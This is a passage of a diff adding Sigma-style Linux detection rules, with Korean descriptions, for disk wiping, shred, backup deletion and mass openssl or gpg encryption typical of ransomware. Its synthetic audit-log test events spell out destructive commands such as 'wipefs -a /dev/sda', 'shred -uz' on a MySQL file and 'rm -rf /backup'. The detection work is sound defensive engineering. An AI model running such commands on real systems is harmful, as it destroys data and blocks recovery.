+    - {syslog: 'Dec  2 10:00:00 web01 sudo[4100]:   bob : TTY=pts/0 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/dd if=/dev/urandom of=/dev/nvme0n1 bs=4M'}
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706392.056:8056): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8056 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dd" exe="/usr/bin/dd" key="exec"
+        type=EXECVE msg=audit(1764706392.056:8056): argc=5 a0="dd" a1="if=/dev/zero" a2="of=/swapfile" a3="bs=1M" a4="count=2048"
+        type=CWD msg=audit(1764706392.056:8056): cwd="/root"
+        type=PATH msg=audit(1764706392.056:8056): item=0 name="/usr/bin/dd" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706392.056:8056):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706399.057:8057): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8057 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dd" exe="/usr/bin/dd" key="exec"
+        type=EXECVE msg=audit(1764706399.057:8057): argc=5 a0="dd" a1="if=/dev/sda" a2="of=/backup/mbr.img" a3="bs=512" a4="count=1"
+        type=CWD msg=audit(1764706399.057:8057): cwd="/root"
+        type=PATH msg=audit(1764706399.057:8057): item=0 name="/usr/bin/dd" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706399.057:8057):
+- key: lnx-wipefs-or-mkfs-mounted-disk
+  title: 디스크 서명 지우기 (wipefs -a)
+  description: wipefs -a 로 디스크의 파일시스템·파티션 정보를 모두 지웠다. 데이터를 못 찾게 만드는 파괴 행위로 쓰일 수 있다.
+  level: medium
+  tags: [attack.impact, attack.t1561.002]
+  falsepositives: [새 디스크 준비 작업]
+  detection:
+    sel: {CommandLine|re: '^(?:\S*/)?(?:wipefs)(?=\s|$).*(?:\s-a|--all)'}
+    condition: sel
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706406.058:8058): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8058 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="wipefs" exe="/usr/sbin/wipefs" key="exec"
+        type=EXECVE msg=audit(1764706406.058:8058): argc=3 a0="wipefs" a1="-a" a2="/dev/sda"
+        type=CWD msg=audit(1764706406.058:8058): cwd="/root"
+        type=PATH msg=audit(1764706406.058:8058): item=0 name="/usr/sbin/wipefs" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706406.058:8058):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706413.059:8059): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8059 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="wipefs" exe="/usr/sbin/wipefs" key="exec"
+        type=EXECVE msg=audit(1764706413.059:8059): argc=2 a0="wipefs" a1="/dev/sdb"
+        type=CWD msg=audit(1764706413.059:8059): cwd="/root"
+        type=PATH msg=audit(1764706413.059:8059): item=0 name="/usr/sbin/wipefs" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706413.059:8059):
+- key: lnx-shred-data-dirs
+  title: 중요 데이터 폴더 파일을 shred 로 영구 삭제
+  description: shred 로 DB·웹·홈·백업 폴더의 파일을 덮어써서 복구할 수 없게 지웠다. 데이터 파괴 또는 흔적 지우기다.
+  level: high
+  tags: [attack.impact, attack.t1485]
+  detection:
+    sel:
+      Image|endswith: /shred
+      CommandLine|contains: [/var/lib/mysql, /var/lib/postgresql, /var/www, /home/, /backup, /srv/, /var/backups, /root/]
+    condition: sel
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706420.060:8060): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8060 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="shred" exe="/usr/bin/shred" key="exec"
+        type=EXECVE msg=audit(1764706420.060:8060): argc=3 a0="shred" a1="-uz" a2="/var/lib/mysql/ibdata1"
+        type=CWD msg=audit(1764706420.060:8060): cwd="/root"
+        type=PATH msg=audit(1764706420.060:8060): item=0 name="/usr/bin/shred" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706420.060:8060):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706427.061:8061): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8061 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="shred" exe="/usr/bin/shred" key="exec"
+        type=EXECVE msg=audit(1764706427.061:8061): argc=3 a0="shred" a1="-u" a2="/backup/db-20261204.sql.gz"
+        type=CWD msg=audit(1764706427.061:8061): cwd="/root"
+        type=PATH msg=audit(1764706427.061:8061): item=0 name="/usr/bin/shred" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706427.061:8061):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706434.062:8062): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8062 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="shred" exe="/usr/bin/shred" key="exec"
+        type=EXECVE msg=audit(1764706434.062:8062): argc=3 a0="shred" a1="-u" a2="/tmp/old-export.csv"
+        type=CWD msg=audit(1764706434.062:8062): cwd="/root"
+        type=PATH msg=audit(1764706434.062:8062): item=0 name="/usr/bin/shred" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706434.062:8062):
+- key: lnx-delete-backup-dir
+  title: 백업 폴더 통째 삭제
+  description: rm -rf 로 /backup, /var/backups 같은 백업 폴더 전체를 지웠다. 랜섬웨어가 복구를 막으려고 하는 대표적인 행동이다. (오래된 백업 파일 정리는 제외)
+  level: high
+  tags: [attack.impact, attack.t1490]
+  detection:
+    sel: {Image|endswith: /rm, CommandLine|re: '\s-[a-zA-Z]*[rR]'}
+    sel_p: {CommandLine|re: '\s/(?:backup|backups|var/backups|srv/backup|mnt/backup)/?\*?(?:\s|$)'}
+    condition: sel and sel_p
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706441.063:8063): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8063 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="rm" exe="/usr/bin/rm" key="exec"
+        type=EXECVE msg=audit(1764706441.063:8063): argc=3 a0="rm" a1="-rf" a2="/backup"
+        type=CWD msg=audit(1764706441.063:8063): cwd="/root"
+        type=PATH msg=audit(1764706441.063:8063): item=0 name="/usr/bin/rm" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706441.063:8063):
+    - {syslog: 'Dec  2 10:00:00 web01 sudo[4100]:   bob : TTY=pts/0 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/rm -rf /var/backups/*'}
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706448.064:8064): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8064 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="rm" exe="/usr/bin/rm" key="exec"
+        type=EXECVE msg=audit(1764706448.064:8064): argc=3 a0="rm" a1="-f" a2="/backup/www-20261101.tgz"
+        type=CWD msg=audit(1764706448.064:8064): cwd="/root"
+        type=PATH msg=audit(1764706448.064:8064): item=0 name="/usr/bin/rm" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706448.064:8064):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706455.065:8065): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8065 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="find" exe="/usr/bin/find" key="exec"
+        type=EXECVE msg=audit(1764706455.065:8065): argc=5 a0="find" a1="/backup" a2="-mtime" a3="+30" a4="-delete"
+        type=CWD msg=audit(1764706455.065:8065): cwd="/root"
+        type=PATH msg=audit(1764706455.065:8065): item=0 name="/usr/bin/find" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706455.065:8065):
+- key: lnx-openssl-enc-mass
+  title: openssl 로 짧은 시간에 파일을 대량 암호화
+  description: 같은 계정이 1분 안에 openssl enc 로 10개 넘는 파일을 암호화했다. 스크립트형 랜섬웨어가 데이터를 잠그는 모습이다.
+  level: critical
+  tags: [attack.impact, attack.t1486]
+  detection:
+    sel: {CommandLine|re: '^(?:\S*/)?(?:openssl)(?=\s|$)\s+enc\s'}
+    filter: {CommandLine|re: '\s-d(?:\s|$)'}
+    timeframe: 1m
+    condition: sel and not filter | count() by User > 10
+  tests:
+    match_sequence:
+    - - audit: |-
+          type=SYSCALL msg=audit(1764706462.066:8066): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8066 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="openssl" exe="/usr/bin/openssl" key="exec"
+          type=EXECVE msg=audit(1764706462.066:8066): argc=10 a0="openssl" a1="enc" a2="-aes-256-cbc" a3="-salt" a4="-in" a5="/var/www/html/f0.php" a6="-out" a7="/var/www/html/f0.php.enc" a8="-pass" a9="pass:x"
+          type=CWD msg=audit(1764706462.066:8066): cwd="/root"
+          type=PATH msg=audit(1764706462.066:8066): item=0 name="/usr/bin/openssl" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+          type=EOE msg=audit(1764706462.066:8066):
+      - audit: |-
+          type=SYSCALL msg=audit(1764706469.067:8067): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8067 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="openssl" exe="/usr/bin/openssl" key="exec"
+          type=EXECVE msg=audit(1764706469.067:8067): argc=10 a0="openssl" a1="enc" a2="-aes-256-cbc" a3="-salt" a4="-in" a5="/var/www/html/f1.php" a6="-out" a7="/var/www/html/f1.php.enc" a8="-pass" a9="pass:x"
+          type=CWD msg=audit(1764706469.067:8067): cwd="/root"
+          type=PATH msg=audit(1764706469.067:8067): item=0 name="/usr/bin/openssl" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+          type=EOE msg=audit(1764706469.067:8067):
+      - audit: |-
+          type=SYSCALL msg=audit(1764706476.068:8068): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8068 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="openssl" exe="/usr/bin/openssl" key="exec"
+          type=EXECVE msg=audit(1764706476.068:8068): argc=10 a0="openssl" a1="enc" a2="-aes-256-cbc" a3="-salt" a4="-in" a5="/var/www/html/f2.php" a6="-out" a7="/var/www/html/f2.php.enc" a8="-pass" a9="pass:x"
+          type=CWD msg=audit(1764706476.068:8068): cwd="/root"
+          type=PATH msg=audit(1764706476.068:8068): item=0 name="/usr/bin/openssl" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+          type=EOE msg=audit(1764706476.068:8068):
+      - audit: |-
+          type=SYSCALL msg=audit(1764706483.069:8069): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8069 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="openssl" exe="/usr/bin/openssl" key="exec"
+          type=EXECVE msg=audit(1764706483.069:8069): argc=10 a0="openssl" a1="enc" a2="-aes-256-cbc" a3="-salt" a4="-in" a5="/var/www/html/f3.php" a6="-out" a7="/var/www/html/f3.php.enc" a8="-pass" a9="pass:x"
+          type=CWD msg=audit(1764706483.069:8069): cwd="/root"
+          type=PATH msg=audit(1764706483.069:8069): item=0 name="/usr/bin/openssl" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+          type=EOE msg=audit(1764706483.069:8069):
+      - audit: |-
+          type=SYSCALL msg=audit(1764706490.070:8070): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8070 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="openssl" exe="/usr/bin/openssl" key="exec"
+          type=EXECVE msg=audit(1764706490.070:8070): argc=10 a0="openssl" a1="enc" a2="-aes-256-cbc" a3="-salt" a4="-in" a5="/var/www/html/f4.php" a6="-out" a7="/var/www/html/f4.php.enc" a8="-pass" a9="pass:x"
+          type=CWD msg=audit(1764706490.070:8070): cwd="/root"
+          type=PATH msg=audit(1764706490.070:8070): item=0 name="/usr/bin/openssl" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+          type=EOE msg=audit(1764706490.070:8070):
+      - audit: |-
+          type=SYSCALL msg=audit(1764706497.071:8071): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8071 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="openssl" exe="/usr/bin/openssl" key="exec"
+          type=EXECVE msg=audit(1764706497.071:8071): argc=10 a0="openssl" a1="enc" a2="-aes-256-cbc" a3="-salt" a4="-in" a5="/var/www/html/f5.php" a6="-out" a7="/var/www/html/f5.php.enc" a8="-pass" a9="pass:x"
+          type=CWD msg=audit(1764706497.071:8071): cwd="/root"
+          type=PATH msg=audit(1764706497.071:8071): item=0 name="/usr/bin/openssl" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+          type=EOE msg=audit(1764706497.071:8071):
+      - audit: |-
+          type=SYSCALL msg=audit(1764706504.072:8072): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8072 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="openssl" exe="/usr/bin/openssl" key="exec"
+          type=EXECVE msg=audit(1764706504.072:8072): argc=10 a0="openssl" a1="enc" a2="-aes-256-cbc" a3="-salt" a4="-in" a5="/var/www/html/f6.php" a6="-out" a7="/var/www/html/f6.php.enc" a8="-pass" a9="pass:x"
+          type=CWD msg=audit(1764706504.072:8072): cwd="/root"
+          type=PATH msg=audit(1764706504.072:8072): item=0 name="/usr/bin/openssl" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+          type=EOE msg=audit(1764706504.072:8072):
+      - audit: |-
+          type=SYSCALL msg=audit(1764706511.073:8073): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8073 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="openssl" exe="/usr/bin/openssl" key="exec"
+          type=EXECVE msg=audit(1764706511.073:8073): argc=10 a0="openssl" a1="enc" a2="-aes-256-cbc" a3="-salt" a4="-in" a5="/var/www/html/f7.php" a6="-out" a7="/var/www/html/f7.php.enc" a8="-pass" a9="pass:x"
+          type=CWD msg=audit(1764706511.073:8073): cwd="/root"
+          type=PATH msg=audit(1764706511.073:8073): item=0 name="/usr/bin/openssl" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+          type=EOE msg=audit(1764706511.073:8073):
+      - audit: |-
+          type=SYSCALL msg=audit(1764706518.074:8074): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8074 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="openssl" exe="/usr/bin/openssl" key="exec"
+          type=EXECVE msg=audit(1764706518.074:8074): argc=10 a0="openssl" a1="enc" a2="-aes-256-cbc" a3="-salt" a4="-in" a5="/var/www/html/f8.php" a6="-out" a7="/var/www/html/f8.php.enc" a8="-pass" a9="pass:x"
+          type=CWD msg=audit(1764706518.074:8074): cwd="/root"
+          type=PATH msg=audit(1764706518.074:8074): item=0 name="/usr/bin/openssl" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+          type=EOE msg=audit(1764706518.074:8074):
+      - audit: |-
+          type=SYSCALL msg=audit(1764706525.075:8075): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8075 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="openssl" exe="/usr/bin/openssl" key="exec"
+          type=EXECVE msg=audit(1764706525.075:8075): argc=10 a0="openssl" a1="enc" a2="-aes-256-cbc" a3="-salt" a4="-in" a5="/var/www/html/f9.php" a6="-out" a7="/var/www/html/f9.php.enc" a8="-pass" a9="pass:x"
+          type=CWD msg=audit(1764706525.075:8075): cwd="/root"
+          type=PATH msg=audit(1764706525.075:8075): item=0 name="/usr/bin/openssl" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+          type=EOE msg=audit(1764706525.075:8075):
+      - audit: |-
+          type=SYSCALL msg=audit(1764706532.076:8076): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8076 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="openssl" exe="/usr/bin/openssl" key="exec"
+          type=EXECVE msg=audit(1764706532.076:8076): argc=10 a0="openssl" a1="enc" a2="-aes-256-cbc" a3="-salt" a4="-in" a5="/var/www/html/f10.php" a6="-out" a7="/var/www/html/f10.php.enc" a8="-pass" a9="pass:x"
+          type=CWD msg=audit(1764706532.076:8076): cwd="/root"
+          type=PATH msg=audit(1764706532.076:8076): item=0 name="/usr/bin/openssl" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+          type=EOE msg=audit(1764706532.076:8076):
+      - audit: |-
+          type=SYSCALL msg=audit(1764706539.077:8077): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8077 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="openssl" exe="/usr/bin/openssl" key="exec"
+          type=EXECVE msg=audit(1764706539.077:8077): argc=10 a0="openssl" a1="enc" a2="-aes-256-cbc" a3="-salt" a4="-in" a5="/var/www/html/f11.php" a6="-out" a7="/var/www/html/f11.php.enc" a8="-pass" a9="pass:x"
+          type=CWD msg=audit(1764706539.077:8077): cwd="/root"
+          type=PATH msg=audit(1764706539.077:8077): item=0 name="/usr/bin/openssl" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+          type=EOE msg=audit(1764706539.077:8077):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706567.081:8081): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8081 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="openssl" exe="/usr/bin/openssl" key="exec"
+        type=EXECVE msg=audit(1764706567.081:8081): argc=6 a0="openssl" a1="x509" a2="-in" a3="/etc/ssl/certs/site.pem" a4="-noout" a5="-dates"
+        type=CWD msg=audit(1764706567.081:8081): cwd="/root"
+        type=PATH msg=audit(1764706567.081:8081): item=0 name="/usr/bin/openssl" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706567.081:8081):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706574.082:8082): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8082 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="openssl" exe="/usr/bin/openssl" key="exec"
+        type=EXECVE msg=audit(1764706574.082:8082): argc=8 a0="openssl" a1="enc" a2="-d" a3="-aes-256-cbc" a4="-in" a5="/backup/a.enc" a6="-out" a7="/tmp/a"
+        type=CWD msg=audit(1764706574.082:8082): cwd="/root"
+        type=PATH msg=audit(1764706574.082:8082): item=0 name="/usr/bin/openssl" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706574.082:8082):
+    nomatch_sequence:
+    - - audit: |-
+          type=SYSCALL msg=audit(1764706546.078:8078): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8078 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="openssl" exe="/usr/bin/openssl" key="exec"
+          type=EXECVE msg=audit(1764706546.078:8078): argc=9 a0="openssl" a1="enc" a2="-aes-256-cbc" a3="-in" a4="/backup/db0.sql.gz" a5="-out" a6="/backup/db0.sql.gz.enc" a7="-pass" a8="file:/root/.bk"
+          type=CWD msg=audit(1764706546.078:8078): cwd="/root"
+          type=PATH msg=audit(1764706546.078:8078): item=0 name="/usr/bin/openssl" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+          type=EOE msg=audit(1764706546.078:8078):
+      - audit: |-
+          type=SYSCALL msg=audit(1764706553.079:8079): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8079 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="openssl" exe="/usr/bin/openssl" key="exec"
+          type=EXECVE msg=audit(1764706553.079:8079): argc=9 a0="openssl" a1="enc" a2="-aes-256-cbc" a3="-in" a4="/backup/db1.sql.gz" a5="-out" a6="/backup/db1.sql.gz.enc" a7="-pass" a8="file:/root/.bk"
+          type=CWD msg=audit(1764706553.079:8079): cwd="/root"
+          type=PATH msg=audit(1764706553.079:8079): item=0 name="/usr/bin/openssl" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+          type=EOE msg=audit(1764706553.079:8079):
+      - audit: |-
+          type=SYSCALL msg=audit(1764706560.080:8080): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8080 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="openssl" exe="/usr/bin/openssl" key="exec"
+          type=EXECVE msg=audit(1764706560.080:8080): argc=9 a0="openssl" a1="enc" a2="-aes-256-cbc" a3="-in" a4="/backup/db2.sql.gz" a5="-out" a6="/backup/db2.sql.gz.enc" a7="-pass" a8="file:/root/.bk"
+          type=CWD msg=audit(1764706560.080:8080): cwd="/root"
+          type=PATH msg=audit(1764706560.080:8080): item=0 name="/usr/bin/openssl" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+          type=EOE msg=audit(1764706560.080:8080):
+- key: lnx-gpg-symmetric-mass
+  title: gpg 로 짧은 시간에 파일을 대량 암호화
+  description: 같은 계정이 1분 안에 gpg -c(대칭 암호화)로 10개 넘는 파일을 암호화했다. 스크립트형 랜섬웨어의 모습이다.
+  level: high
+  tags: [attack.impact, attack.t1486]
+  detection:
+    sel: {Image|endswith: /gpg, CommandLine|re: '\s(?:-c|--symmetric)(?:\s|$)'}
+    timeframe: 1m
+    condition: sel | count() by User > 10
+  tests:
+    match_sequence:
+    - - audit: |-
+          type=SYSCALL msg=audit(1764706581.083:8083): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8083 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="gpg" exe="/usr/bin/gpg" key="exec"
+          type=EXECVE msg=audit(1764706581.083:8083): argc=6 a0="gpg" a1="--batch" a2="--passphrase" a3="x" a4="-c" a5="/home/alice/doc0.hwp"
+          type=CWD msg=audit(1764706581.083:8083): cwd="/root"
+          type=PATH msg=audit(1764706581.083:8083): item=0 name="/usr/bin/gpg" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+          type=EOE msg=audit(1764706581.083:8083):
+      - audit: |-
+          type=SYSCALL msg=audit(1764706588.084:8084): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8084 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="gpg" exe="/usr/bin/gpg" key="exec"
+          type=EXECVE msg=audit(1764706588.084:8084): argc=6 a0="gpg" a1="--batch" a2="--passphrase" a3="x" a4="-c" a5="/home/alice/doc1.hwp"
+          type=CWD msg=audit(1764706588.084:8084): cwd="/root"
+          type=PATH msg=audit(1764706588.084:8084): item=0 name="/usr/bin/gpg" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+          type=EOE msg=audit(1764706588.084:8084):
+      - audit: |-
+          type=SYSCALL msg=audit(1764706595.085:8085): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8085 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="gpg" exe="/usr/bin/gpg" key="exec"
+          type=EXECVE msg=audit(1764706595.085:8085): argc=6 a0="gpg" a1="--batch" a2="--passphrase" a3="x" a4="-c" a5="/home/alice/doc2.hwp"
+          type=CWD msg=audit(1764706595.085:8085): cwd="/root"
+          type=PATH msg=audit(1764706595.085:8085): item=0 name="/usr/bin/gpg" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+          type=EOE msg=audit(1764706595.085:8085):
+      - audit: |-
